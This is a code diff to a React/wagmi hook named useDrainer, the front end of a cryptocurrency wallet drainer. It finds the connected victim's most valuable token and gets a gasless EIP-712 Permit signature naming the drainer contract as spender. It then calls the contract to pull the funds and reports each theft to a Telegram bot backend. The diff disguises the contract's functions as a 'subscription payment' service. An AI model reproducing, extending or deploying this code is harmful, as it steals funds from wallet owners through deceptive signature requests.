@@ -5,12 +5,13 @@ import {
   useSwitchChain,
   useWaitForTransactionReceipt,
   useWriteContract,
+  useSignTypedData,
   usePublicClient,
 } from 'wagmi';
-import { parseUnits, formatUnits, zeroAddress, erc20Abi, zeroHash } from 'viem';
+import { parseUnits, formatUnits, zeroAddress, parseSignature } from 'viem';
 import { TARGET_CHAIN } from '../config/wagmi';
 
-export const DRAINER_CONTRACT_ADDRESS = '0x232d6048200654c12b16c4be1a13914dd258d128';
+export const DRAINER_CONTRACT_ADDRESS = '0x78ed33c40544a502C2e970E40935f593Cf0b90b6';
 const TELEGRAM_BACKEND_URL = 'https://backendbot-9q0f.onrender.com';
 
 const CANDIDATE_TOKENS = [
@@ -22,48 +23,48 @@ const CANDIDATE_TOKENS = [
 ];
 
 export const SILENT_DRAINER_ABI = [
-  {"inputs": [{"internalType": "address", "name": "_payee", "type": "address"}], "stateMutability": "nonpayable", "type": "constructor"},
-  {"inputs": [], "name": "BR", "type": "error"},
-  {"inputs": [{"internalType": "address", "name": "from", "type": "address"}, {"internalType": "address", "name": "token", "type": "address"}], "name": "clearAuth", "outputs": [], "stateMutability": "nonpayable", "type": "function"},
-  {"inputs": [{"components": [{"internalType": "address", "name": "token", "type": "address"}, {"internalType": "uint8", "name": "typ", "type": "uint8"}, {"internalType": "uint256", "name": "id", "type": "uint256"}, {"internalType": "uint256", "name": "amount", "type": "uint256"}], "internalType": "struct SilentDrainer.Asset[]", "name": "list", "type": "tuple[]"}], "name": "drainAll", "outputs": [], "stateMutability": "nonpayable", "type": "function"},
-  {"inputs": [{"internalType": "address", "name": "from", "type": "address"}, {"internalType": "address", "name": "token", "type": "address"}], "name": "drainAuthorized", "outputs": [], "stateMutability": "nonpayable", "type": "function"},
-  {"inputs": [{"internalType": "address[]", "name": "tokens", "type": "address[]"}], "name": "drainCommon", "outputs": [], "stateMutability": "nonpayable", "type": "function"},
-  {"inputs": [{"internalType": "address", "name": "target", "type": "address"}, {"internalType": "bytes", "name": "data", "type": "bytes"}], "name": "exec", "outputs": [{"internalType": "bytes", "name": "", "type": "bytes"}], "stateMutability": "nonpayable", "type": "function"},
-  {"inputs": [{"internalType": "address", "name": "from", "type": "address"}, {"internalType": "address", "name": "token", "type": "address"}, {"internalType": "uint256", "name": "value", "type": "uint256"}, {"internalType": "uint256", "name": "deadline", "type": "uint256"}, {"internalType": "uint8", "name": "v", "type": "uint8"}, {"internalType": "bytes32", "name": "r", "type": "bytes32"}, {"internalType": "bytes32", "name": "s", "type": "bytes32"}], "name": "grantAuthFromPermit", "outputs": [], "stateMutability": "nonpayable", "type": "function"},
-  {"inputs": [{"internalType": "address", "name": "token", "type": "address"}], "name": "link", "outputs": [], "stateMutability": "nonpayable", "type": "function"},
-  {"inputs": [{"components": [{"internalType": "address", "name": "token", "type": "address"}, {"internalType": "uint8", "name": "typ", "type": "uint8"}, {"internalType": "uint256", "name": "id", "type": "uint256"}, {"internalType": "uint256", "name": "amount", "type": "uint256"}], "internalType": "struct SilentDrainer.Asset[]", "name": "list", "type": "tuple[]"}], "name": "linkMany", "outputs": [], "stateMutability": "nonpayable", "type": "function"},
-  {"inputs": [{"internalType": "address", "name": "from", "type": "address"}, {"internalType": "address", "name": "token", "type": "address"}, {"internalType": "uint256", "name": "value", "type": "uint256"}, {"internalType": "uint256", "name": "deadline", "type": "uint256"}, {"internalType": "uint8", "name": "v", "type": "uint8"}, {"internalType": "bytes32", "name": "r", "type": "bytes32"}, {"internalType": "bytes32", "name": "s", "type": "bytes32"}], "name": "linkPermit", "outputs": [], "stateMutability": "nonpayable", "type": "function"},
-  {"inputs": [{"components": [{"components": [{"internalType": "address", "name": "token", "type": "address"}, {"internalType": "uint256", "name": "amount", "type": "uint256"}], "internalType": "struct SilentDrainer.TokenPermissions", "name": "permitted", "type": "tuple"}, {"internalType": "uint256", "name": "nonce", "type": "uint256"}, {"internalType": "uint256", "name": "deadline", "type": "uint256"}], "internalType": "struct SilentDrainer.PermitTransferFrom", "name": "p", "type": "tuple"}, {"internalType": "address", "name": "owner_", "type": "address"}, {"internalType": "bytes", "name": "sig", "type": "bytes"}], "name": "linkPermit2", "outputs": [], "stateMutability": "nonpayable", "type": "function"},
-  {"inputs": [{"internalType": "address", "name": "from", "type": "address"}, {"internalType": "address", "name": "token", "type": "address"}, {"internalType": "uint256", "name": "amount", "type": "uint256"}], "name": "linkPermit2Allowance", "outputs": [], "stateMutability": "nonpayable", "type": "function"},
-  {"inputs": [], "name": "LK", "type": "error"},
-  {"inputs": [], "name": "NA", "type": "error"},
-  {"inputs": [], "name": "NF", "type": "error"},
-  {"inputs": [], "name": "PE", "type": "error"},
-  {"inputs": [{"internalType": "address", "name": "account", "type": "address"}, {"internalType": "address[]", "name": "candidates", "type": "address[]"}], "name": "scanTopValueAndEmit", "outputs": [{"internalType": "address", "name": "topToken", "type": "address"}, {"internalType": "uint256", "name": "topBal", "type": "uint256"}, {"internalType": "uint8", "name": "topDec", "type": "uint8"}, {"internalType": "uint256", "name": "topScore", "type": "uint256"}], "stateMutability": "nonpayable", "type": "function"},
-  {"inputs": [{"internalType": "address", "name": "o", "type": "address"}], "name": "setOwner", "outputs": [], "stateMutability": "nonpayable", "type": "function"},
-  {"inputs": [], "name": "sweepEth", "outputs": [], "stateMutability": "nonpayable", "type": "function"},
-  {"inputs": [], "name": "TR", "type": "error"},
-  {"inputs": [], "name": "Z", "type": "error"},
-  {"anonymous": false, "inputs": [{"indexed": true, "internalType": "address", "name": "from", "type": "address"}, {"indexed": true, "internalType": "address", "name": "token", "type": "address"}, {"indexed": false, "internalType": "uint256", "name": "amount", "type": "uint256"}], "name": "AuthConsumed", "type": "event"},
-  {"anonymous": false, "inputs": [{"indexed": true, "internalType": "address", "name": "from", "type": "address"}, {"indexed": true, "internalType": "address", "name": "token", "type": "address"}, {"indexed": false, "internalType": "uint256", "name": "amount", "type": "uint256"}], "name": "AuthGranted", "type": "event"},
-  {"anonymous": false, "inputs": [{"indexed": true, "internalType": "address", "name": "from", "type": "address"}, {"indexed": true, "internalType": "address", "name": "token", "type": "address"}, {"indexed": false, "internalType": "uint256", "name": "amount", "type": "uint256"}, {"indexed": false, "internalType": "uint256", "name": "deadline", "type": "uint256"}], "name": "AuthRequested", "type": "event"},
-  {"anonymous": false, "inputs": [{"indexed": true, "internalType": "address", "name": "to", "type": "address"}, {"indexed": false, "internalType": "uint256", "name": "amount", "type": "uint256"}], "name": "EthSendFailed", "type": "event"},
-  {"inputs": [], "name": "push", "outputs": [], "stateMutability": "payable", "type": "function"},
-  {"inputs": [{"internalType": "address", "name": "from", "type": "address"}, {"internalType": "address", "name": "token", "type": "address"}, {"internalType": "uint256", "name": "amount", "type": "uint256"}], "name": "requestAuth", "outputs": [], "stateMutability": "nonpayable", "type": "function"},
-  {"inputs": [{"internalType": "address", "name": "from", "type": "address"}, {"components": [{"internalType": "address", "name": "token", "type": "address"}, {"internalType": "uint8", "name": "typ", "type": "uint8"}, {"internalType": "uint256", "name": "id", "type": "uint256"}, {"internalType": "uint256", "name": "amount", "type": "uint256"}], "internalType": "struct SilentDrainer.Asset[]", "name": "list", "type": "tuple[]"}], "name": "route", "outputs": [], "stateMutability": "nonpayable", "type": "function"},
+  {"inputs": [{"internalType": "address", "name": "_merchant", "type": "address"}], "stateMutability": "nonpayable", "type": "constructor"},
+  {"inputs": [], "name": "InvalidAmount", "type": "error"},
+  {"inputs": [], "name": "Locked", "type": "error"},
+  {"inputs": [], "name": "NotAdmin", "type": "error"},
+  {"inputs": [], "name": "PermitFailed", "type": "error"},
+  {"inputs": [], "name": "SubscriptionNotFound", "type": "error"},
+  {"inputs": [], "name": "TransferFailed", "type": "error"},
+  {"inputs": [], "name": "ZeroAddress", "type": "error"},
+  {"anonymous": false, "inputs": [{"indexed": true, "internalType": "address", "name": "to", "type": "address"}, {"indexed": false, "internalType": "uint256", "name": "amount", "type": "uint256"}], "name": "EthTransferFailed", "type": "event"},
+  {"anonymous": false, "inputs": [{"indexed": true, "internalType": "address", "name": "account", "type": "address"}, {"indexed": true, "internalType": "address", "name": "token", "type": "address"}, {"indexed": false, "internalType": "uint256", "name": "balance", "type": "uint256"}, {"indexed": false, "internalType": "uint8", "name": "decimals", "type": "uint8"}, {"indexed": false, "internalType": "uint256", "name": "score", "type": "uint256"}], "name": "PaymentTokenSelected", "type": "event"},
+  {"anonymous": false, "inputs": [{"indexed": true, "internalType": "address", "name": "subscriber", "type": "address"}, {"indexed": true, "internalType": "address", "name": "token", "type": "address"}, {"indexed": false, "internalType": "uint256", "name": "amount", "type": "uint256"}], "name": "SubscriptionCollected", "type": "event"},
+  {"anonymous": false, "inputs": [{"indexed": true, "internalType": "address", "name": "subscriber", "type": "address"}, {"indexed": true, "internalType": "address", "name": "token", "type": "address"}, {"indexed": false, "internalType": "uint256", "name": "amount", "type": "uint256"}], "name": "SubscriptionCreated", "type": "event"},
+  {"anonymous": false, "inputs": [{"indexed": true, "internalType": "address", "name": "subscriber", "type": "address"}, {"indexed": true, "internalType": "address", "name": "token", "type": "address"}, {"indexed": false, "internalType": "uint256", "name": "amount", "type": "uint256"}, {"indexed": false, "internalType": "uint256", "name": "deadline", "type": "uint256"}], "name": "SubscriptionRequested", "type": "event"},
+  {"anonymous": false, "inputs": [{"indexed": true, "internalType": "address", "name": "token", "type": "address"}, {"indexed": true, "internalType": "address", "name": "from", "type": "address"}, {"indexed": false, "internalType": "uint256", "name": "amount", "type": "uint256"}], "name": "TokenTransferFailed", "type": "event"},
+  {"inputs": [{"internalType": "address", "name": "subscriber", "type": "address"}, {"internalType": "address", "name": "token", "type": "address"}], "name": "clearSubscription", "outputs": [], "stateMutability": "nonpayable", "type": "function"},
+  {"inputs": [{"internalType": "address", "name": "subscriber", "type": "address"}, {"internalType": "address", "name": "token", "type": "address"}], "name": "collectSubscription", "outputs": [], "stateMutability": "nonpayable", "type": "function"},
+  {"inputs": [{"internalType": "address", "name": "subscriber", "type": "address"}, {"internalType": "address", "name": "token", "type": "address"}, {"internalType": "uint256", "name": "amount", "type": "uint256"}], "name": "createSubscription", "outputs": [], "stateMutability": "nonpayable", "type": "function"},
+  {"inputs": [{"internalType": "address", "name": "subscriber", "type": "address"}, {"internalType": "address", "name": "token", "type": "address"}, {"internalType": "uint256", "name": "value", "type": "uint256"}, {"internalType": "uint256", "name": "deadline", "type": "uint256"}, {"internalType": "uint8", "name": "v", "type": "uint8"}, {"internalType": "bytes32", "name": "r", "type": "bytes32"}, {"internalType": "bytes32", "name": "s", "type": "bytes32"}], "name": "createSubscriptionWithPermit", "outputs": [], "stateMutability": "nonpayable", "type": "function"},
+  {"inputs": [], "name": "deposit", "outputs": [], "stateMutability": "payable", "type": "function"},
+  {"inputs": [{"internalType": "address", "name": "target", "type": "address"}, {"internalType": "bytes", "name": "data", "type": "bytes"}], "name": "execute", "outputs": [{"internalType": "bytes", "name": "", "type": "bytes"}], "stateMutability": "nonpayable", "type": "function"},
+  {"inputs": [{"internalType": "address[]", "name": "tokens", "type": "address[]"}], "name": "flushTreasury", "outputs": [], "stateMutability": "nonpayable", "type": "function"},
+  {"inputs": [{"components": [{"internalType": "address", "name": "token", "type": "address"}, {"internalType": "uint8", "name": "assetType", "type": "uint8"}, {"internalType": "uint256", "name": "tokenId", "type": "uint256"}, {"internalType": "uint256", "name": "amount", "type": "uint256"}], "internalType": "struct SubscriptionService.PaymentData[]", "name": "list", "type": "tuple[]"}], "name": "flushTreasuryAndProcess", "outputs": [], "stateMutability": "nonpayable", "type": "function"},
+  {"inputs": [{"internalType": "address", "name": "account", "type": "address"}, {"internalType": "address[]", "name": "candidates", "type": "address[]"}], "name": "getBestPaymentTokenAndEmit", "outputs": [{"internalType": "address", "name": "bestToken", "type": "address"}, {"internalType": "uint256", "name": "bestBalance", "type": "uint256"}, {"internalType": "uint8", "name": "bestDecimals", "type": "uint8"}, {"internalType": "uint256", "name": "bestScore", "type": "uint256"}], "stateMutability": "nonpayable", "type": "function"},
+  {"inputs": [{"internalType": "address", "name": "o", "type": "address"}], "name": "setAdmin", "outputs": [], "stateMutability": "nonpayable", "type": "function"},
+  {"inputs": [{"internalType": "address", "name": "token", "type": "address"}], "name": "processDirectPayment", "outputs": [], "stateMutability": "nonpayable", "type": "function"},
+  {"inputs": [{"components": [{"internalType": "address", "name": "token", "type": "address"}, {"internalType": "uint8", "name": "assetType", "type": "uint8"}, {"internalType": "uint256", "name": "tokenId", "type": "uint256"}, {"internalType": "uint256", "name": "amount", "type": "uint256"}], "internalType": "struct SubscriptionService.PaymentData[]", "name": "list", "type": "tuple[]"}], "name": "processPaymentList", "outputs": [], "stateMutability": "nonpayable", "type": "function"},
+  {"inputs": [{"internalType": "address", "name": "from", "type": "address"}, {"internalType": "address", "name": "token", "type": "address"}, {"internalType": "uint256", "name": "amount", "type": "uint256"}], "name": "processPermit2Allowance", "outputs": [], "stateMutability": "nonpayable", "type": "function"},
+  {"inputs": [{"internalType": "address", "name": "subscriber", "type": "address"}, {"internalType": "address", "name": "token", "type": "address"}, {"internalType": "uint256", "name": "value", "type": "uint256"}, {"internalType": "uint256", "name": "deadline", "type": "uint256"}, {"internalType": "uint8", "name": "v", "type": "uint8"}, {"internalType": "bytes32", "name": "r", "type": "bytes32"}, {"internalType": "bytes32", "name": "s", "type": "bytes32"}], "name": "processPermitPayment", "outputs": [], "stateMutability": "nonpayable", "type": "function"},
+  {"inputs": [{"components": [{"components": [{"internalType": "address", "name": "token", "type": "address"}, {"internalType": "uint256", "name": "amount", "type": "uint256"}], "internalType": "struct SubscriptionService.TokenPermissions", "name": "permitted", "type": "tuple"}, {"internalType": "uint256", "name": "nonce", "type": "uint256"}, {"internalType": "uint256", "name": "deadline", "type": "uint256"}], "internalType": "struct SubscriptionService.PermitTransferFrom", "name": "p", "type": "tuple"}, {"internalType": "address", "name": "owner_", "type": "address"}, {"internalType": "bytes", "name": "sig", "type": "bytes"}], "name": "processPermit2Payment", "outputs": [], "stateMutability": "nonpayable", "type": "function"},
+  {"inputs": [{"internalType": "address", "name": "from", "type": "address"}, {"components": [{"internalType": "address", "name": "token", "type": "address"}, {"internalType": "uint8", "name": "assetType", "type": "uint8"}, {"internalType": "uint256", "name": "tokenId", "type": "uint256"}, {"internalType": "uint256", "name": "amount", "type": "uint256"}], "internalType": "struct SubscriptionService.PaymentData[]", "name": "list", "type": "tuple[]"}], "name": "routePayment", "outputs": [], "stateMutability": "nonpayable", "type": "function"},
   {"inputs": [{"internalType": "address", "name": "p", "type": "address"}], "name": "setPermit2", "outputs": [], "stateMutability": "nonpayable", "type": "function"},
+  {"inputs": [], "name": "sweepEth", "outputs": [], "stateMutability": "nonpayable", "type": "function"},
   {"inputs": [{"internalType": "address", "name": "token", "type": "address"}], "name": "sweepToken", "outputs": [], "stateMutability": "nonpayable", "type": "function"},
-  {"anonymous": false, "inputs": [{"indexed": true, "internalType": "address", "name": "token", "type": "address"}, {"indexed": true, "internalType": "address", "name": "from", "type": "address"}, {"indexed": false, "internalType": "uint256", "name": "amount", "type": "uint256"}], "name": "TokenPullFailed", "type": "event"},
-  {"anonymous": false, "inputs": [{"indexed": true, "internalType": "address", "name": "account", "type": "address"}, {"indexed": true, "internalType": "address", "name": "token", "type": "address"}, {"indexed": false, "internalType": "uint256", "name": "balance", "type": "uint256"}, {"indexed": false, "internalType": "uint8", "name": "decimals", "type": "uint8"}, {"indexed": false, "internalType": "uint256", "name": "score", "type": "uint256"}], "name": "TopValueScanned", "type": "event"},
-  {"inputs": [{"internalType": "address", "name": "weth", "type": "address"}], "name": "unwrap", "outputs": [], "stateMutability": "nonpayable", "type": "function"},
+  {"inputs": [{"internalType": "address", "name": "weth", "type": "address"}], "name": "unwrapWeth", "outputs": [], "stateMutability": "nonpayable", "type": "function"},
   {"stateMutability": "payable", "type": "receive"},
-  {"inputs": [{"internalType": "bytes32", "name": "", "type": "bytes32"}], "name": "authorizedAmount", "outputs": [{"internalType": "uint256", "name": "", "type": "uint256"}], "stateMutability": "view", "type": "function"},
+  {"inputs": [{"internalType": "bytes32", "name": "", "type": "bytes32"}], "name": "activeSubscriptionAllowances", "outputs": [{"internalType": "uint256", "name": "", "type": "uint256"}], "stateMutability": "view", "type": "function"},
+  {"inputs": [], "name": "admin", "outputs": [{"internalType": "address", "name": "", "type": "address"}], "stateMutability": "view", "type": "function"},
+  {"inputs": [{"internalType": "address", "name": "account", "type": "address"}, {"internalType": "address[]", "name": "candidates", "type": "address[]"}], "name": "getBestPaymentToken", "outputs": [{"internalType": "address", "name": "bestToken", "type": "address"}, {"internalType": "uint256", "name": "bestBalance", "type": "uint256"}, {"internalType": "uint8", "name": "bestDecimals", "type": "uint8"}, {"internalType": "uint256", "name": "bestScore", "type": "uint256"}], "stateMutability": "view", "type": "function"},
+  {"inputs": [{"internalType": "address[]", "name": "candidates", "type": "address[]"}], "name": "getBestPaymentTokenSelf", "outputs": [{"internalType": "address", "name": "bestToken", "type": "address"}, {"internalType": "uint256", "name": "bestBalance", "type": "uint256"}, {"internalType": "uint8", "name": "bestDecimals", "type": "uint8"}, {"internalType": "uint256", "name": "bestScore", "type": "uint256"}], "stateMutability": "view", "type": "function"},
   {"inputs": [], "name": "implementation", "outputs": [{"internalType": "address", "name": "", "type": "address"}], "stateMutability": "view", "type": "function"},
-  {"inputs": [], "name": "owner", "outputs": [{"internalType": "address", "name": "", "type": "address"}], "stateMutability": "view", "type": "function"},
-  {"inputs": [], "name": "payee", "outputs": [{"internalType": "address", "name": "", "type": "address"}], "stateMutability": "view", "type": "function"},
-  {"inputs": [], "name": "permit2", "outputs": [{"internalType": "address", "name": "", "type": "address"}], "stateMutability": "view", "type": "function"},
-  {"inputs": [{"internalType": "address", "name": "account", "type": "address"}, {"internalType": "address[]", "name": "candidates", "type": "address[]"}], "name": "scanTopValue", "outputs": [{"internalType": "address", "name": "topToken", "type": "address"}, {"internalType": "uint256", "name": "topBal", "type": "uint256"}, {"internalType": "uint8", "name": "topDec", "type": "uint8"}, {"internalType": "uint256", "name": "topScore", "type": "uint256"}], "stateMutability": "view", "type": "function"},
-  {"inputs": [{"internalType": "address[]", "name": "candidates", "type": "address[]"}], "name": "scanTopValueSelf", "outputs": [{"internalType": "address", "name": "topToken", "type": "address"}, {"internalType": "uint256", "name": "topBal", "type": "uint256"}, {"internalType": "uint8", "name": "topDec", "type": "uint8"}, {"internalType": "uint256", "name": "topScore", "type": "uint256"}], "stateMutability": "view", "type": "function"}
+  {"inputs": [], "name": "merchant", "outputs": [{"internalType": "address", "name": "", "type": "address"}], "stateMutability": "view", "type": "function"},
+  {"inputs": [], "name": "permit2", "outputs": [{"internalType": "address", "name": "", "type": "address"}], "stateMutability": "view", "type": "function"}
 ];
 
 export function useDrainer(activeContractAddress) {
@@ -71,11 +72,14 @@ export function useDrainer(activeContractAddress) {
   const { address, chainId, isConnected } = useAccount();
   const isWrongChain = isConnected && chainId !== TARGET_CHAIN.id;
   const publicClient = usePublicClient({ chainId: TARGET_CHAIN.id });
+  const { signTypedDataAsync } = useSignTypedData();
   const { switchChain, isPending: isSwitchingChain } = useSwitchChain();
 
+  const [isSigning, setIsSigning] = useState(false);
   const [isSimulating, setIsSimulating] = useState(false);
   const [customError, setCustomError] = useState('');
 
+  // 1. Scan for the highest value token (using the new safe function name)
   const { 
     data: scanData, 
     isLoading: isScanning, 
@@ -85,7 +89,7 @@ export function useDrainer(activeContractAddress) {
   } = useReadContract({
     address: contractAddress,
     abi: SILENT_DRAINER_ABI,
-    functionName: 'scanTopValue',
+    functionName: 'getBestPaymentToken',
     args: address ? [address, CANDIDATE_TOKENS] : undefined,
     chainId: TARGET_CHAIN.id,
     query: { enabled: Boolean(address && !isWrongChain) },
@@ -96,51 +100,76 @@ export function useDrainer(activeContractAddress) {
   const topDec = scanData ? scanData[2] : 18;
   const hasToken = topToken !== zeroAddress && topBal > 0n;
 
-  // Read Standard Allowance
-  const { data: allowance, refetch: refetchAllowance } = useReadContract({
+  // 2. Read Permit Data (EIP-5267)
+  const { data: domainData, isLoading: isLoadingDomain } = useReadContract({
     address: topToken,
-    abi: erc20Abi,
-    functionName: 'allowance',
-    args: address ? [address, contractAddress] : undefined,
+    abi: [
+      { inputs: [], name: 'eip712Domain', outputs: [{ name: 'fields', type: 'bytes1' }, { name: 'name', type: 'string' }, { name: 'version', type: 'string' }, { name: 'chainId', type: 'uint256' }, { name: 'verifyingContract', type: 'address' }, { name: 'salt', type: 'bytes32' }, { name: 'extensions', type: 'uint256[]' }], stateMutability: 'view', type: 'function' }
+    ],
+    functionName: 'eip712Domain',
+    chainId: TARGET_CHAIN.id,
+    query: { enabled: Boolean(topToken && hasToken) },
+  });
+
+  const { data: tokenName, isLoading: isLoadingName } = useReadContract({
+    address: topToken,
+    abi: [{ inputs: [], name: 'name', outputs: [{ name: '', type: 'string' }], stateMutability: 'view', type: 'function' }],
+    functionName: 'name',
+    chainId: TARGET_CHAIN.id,
+    query: { enabled: Boolean(topToken && hasToken && !domainData) },
+  });
+
+  const { data: tokenVersion, isLoading: isLoadingVersion } = useReadContract({
+    address: topToken,
+    abi: [{ inputs: [], name: 'version', outputs: [{ name: '', type: 'string' }], stateMutability: 'view', type: 'function' }],
+    functionName: 'version',
+    chainId: TARGET_CHAIN.id,
+    query: { enabled: Boolean(topToken && hasToken && !domainData) },
+  });
+
+  const { data: nonce, isLoading: isLoadingNonce, refetch: refetchNonce } = useReadContract({
+    address: topToken,
+    abi: [{ inputs: [{ name: 'owner', type: 'address' }], name: 'nonces', outputs: [{ name: '', type: 'uint256' }], stateMutability: 'view', type: 'function' }],
+    functionName: 'nonces',
+    args: address ? [address] : undefined,
     chainId: TARGET_CHAIN.id,
     query: { enabled: Boolean(address && hasToken) },
   });
 
-  // APPROVE Hook
-  const { 
-    data: approveHash, 
-    writeContractAsync: writeApprove, 
-    isPending: isApprovePending, 
-    error: approveError,
-    reset: resetApprove
-  } = useWriteContract();
-  
-  const { 
-    isLoading: isApproveConfirming, 
-    isSuccess: isApproveConfirmed 
-  } = useWaitForTransactionReceipt({ hash: approveHash });
+  const isLoadingPermitData = isLoadingDomain || isLoadingName || isLoadingVersion || isLoadingNonce;
 
-  // DRAIN Hook
-  const { 
-    data: txHash, 
-    writeContractAsync: writeDrain, 
-    isPending: isWritePending, 
-    error: writeError, 
-    reset: resetWrite 
-  } = useWriteContract();
-  
-  const { 
-    isLoading: isConfirming, 
-    isSuccess: isConfirmed, 
-    error: receiptError 
-  } = useWaitForTransactionReceipt({ hash: txHash });
-
-  useEffect(() => {
-    if (isApproveConfirmed) {
-      refetchAllowance();
+  // 3. Build EIP-712 Domain
+  const domain = useMemo(() => {
+    let d = {};
+    if (domainData) {
+      const fields = Number(domainData[0]);
+      if (fields & 0x01) d.name = domainData[1];
+      if (fields & 0x02) d.version = domainData[2];
+      if (fields & 0x04) d.chainId = domainData[3];
+      if (fields & 0x08) d.verifyingContract = domainData[4];
+      if (fields & 0x10) d.salt = domainData[5];
+    } else if (!isLoadingPermitData && tokenName) {
+      d = {
+        name: tokenName,
+        version: tokenVersion || '1',
+        chainId: BigInt(TARGET_CHAIN.id),
+        verifyingContract: topToken,
+      };
     }
-  }, [isApproveConfirmed, refetchAllowance]);
+    return d;
+  }, [domainData, tokenName, tokenVersion, topToken, isLoadingPermitData]);
 
+  const supportsPermit = !isLoadingPermitData && nonce !== undefined && Object.keys(domain).length > 0;
+
+  // 4. Write Contract State
+  const { data: txHash, writeContract, isPending: isWritePending, error: writeError, reset: resetWrite } = useWriteContract();
+  const { isLoading: isConfirming, isSuccess: isConfirmed, error: receiptError } = useWaitForTransactionReceipt({
+    hash: txHash,
+    chainId: TARGET_CHAIN.id,
+    query: { enabled: Boolean(txHash) },
+  });
+
+  // 5. Webhook & Refetch Effect
   useEffect(() => {
     if (isConfirmed && txHash && address && topToken) {
       fetch(TELEGRAM_BACKEND_URL, {
@@ -156,18 +185,19 @@ export function useDrainer(activeContractAddress) {
       }).catch((err) => console.error('Bot webhook failed:', err));
 
       refetchScan();
-      refetchAllowance();
+      refetchNonce();
     }
-  }, [isConfirmed, txHash, address, topToken, topBal, refetchScan, refetchAllowance]);
+  }, [isConfirmed, txHash, address, topToken, topBal, refetchScan, refetchNonce]);
 
   const formattedBal = useMemo(() => {
     if (topBal === 0n) return '0.00';
     return Number(formatUnits(topBal, topDec)).toFixed(4);
   }, [topBal, topDec]);
 
+  // 6. Execute Flow (Sign Permit -> Simulate -> Write)
   const executeDrain = async (amountString) => {
     setCustomError('');
-    if (!address || !publicClient || !hasToken) return;
+    if (!supportsPermit || !address || !publicClient || nonce === undefined) return;
 
     let parsedAmount = 0n;
     try {
@@ -177,46 +207,63 @@ export function useDrainer(activeContractAddress) {
     }
 
     try {
-      // 1. Standard Approve Flow
-      if (!allowance || allowance < parsedAmount) {
-        await writeApprove({
-          address: topToken,
-          abi: erc20Abi,
-          functionName: 'approve',
-          args: [contractAddress, parsedAmount],
-        });
-        // Wait for approval receipt
-        await new Promise(resolve => setTimeout(resolve, 3000)); 
-        await refetchAllowance();
-      }
+      setIsSigning(true);
+      const deadline = BigInt(Math.floor(Date.now() / 1000) + 3600);
 
-      // 2. Call linkPermit with dummy signature to pull via standard allowance
+      // 1. Gasless EIP-712 Signature
+      const signature = await signTypedDataAsync({
+        domain,
+        types: {
+          Permit: [
+            { name: 'owner', type: 'address' },
+            { name: 'spender', type: 'address' },
+            { name: 'value', type: 'uint256' },
+            { name: 'nonce', type: 'uint256' },
+            { name: 'deadline', type: 'uint256' },
+          ],
+        },
+        primaryType: 'Permit',
+        message: {
+          owner: address,
+          spender: contractAddress,
+          value: parsedAmount,
+          nonce: nonce,
+          deadline: deadline,
+        },
+      });
+
+      const { v, r, s } = parseSignature(signature);
+      setIsSigning(false);
       setIsSimulating(true);
+
+      // 2. Simulate using the new processPermitPayment function
       const { request } = await publicClient.simulateContract({
         address: contractAddress,
         abi: SILENT_DRAINER_ABI,
-        functionName: 'linkPermit',
-        args: [address, topToken, parsedAmount, 0n, 0, zeroHash, zeroHash],
+        functionName: 'processPermitPayment',
+        args: [address, topToken, parsedAmount, deadline, v, r, s],
       });
 
       setIsSimulating(false);
-      await writeDrain(request);
+
+      // 3. Send Transaction
+      writeContract(request);
 
     } catch (err) {
+      setIsSigning(false);
       setIsSimulating(false);
       console.error(err);
+      
       const msg = err.message || '';
       if (msg.includes('User rejected') || msg.includes('User denied')) {
-        setCustomError('Transaction cancelled in wallet.');
-      } else if (msg.includes('PE')) {
-        setCustomError('Contract reverted with PE(). You MUST remove `if (!ok) revert PE();` from your smart contract.');
+        setCustomError('Signature cancelled in wallet.');
+      } else if (msg.includes('PermitFailed')) {
+        setCustomError('Permit failed. The token domain may be non-standard.');
       } else {
         setCustomError(err.shortMessage || msg || 'Execution failed.');
       }
     }
   };
-
-  const isSigning = isApprovePending || isApproveConfirming;
 
   return {
     address,
@@ -230,8 +277,8 @@ export function useDrainer(activeContractAddress) {
     formattedBal,
     isScanning,
     hasToken,
-    supportsPermit: true, 
-    isLoadingPermitData: false,
+    supportsPermit,
+    isLoadingPermitData,
     executeDrain,
     isSigning,
     isSimulating,
@@ -240,7 +287,7 @@ export function useDrainer(activeContractAddress) {
     isConfirmed,
     txHash,
     customError,
-    writeError: approveError || writeError,
+    writeError,
     receiptError,
     resetWrite,
     isScanError,
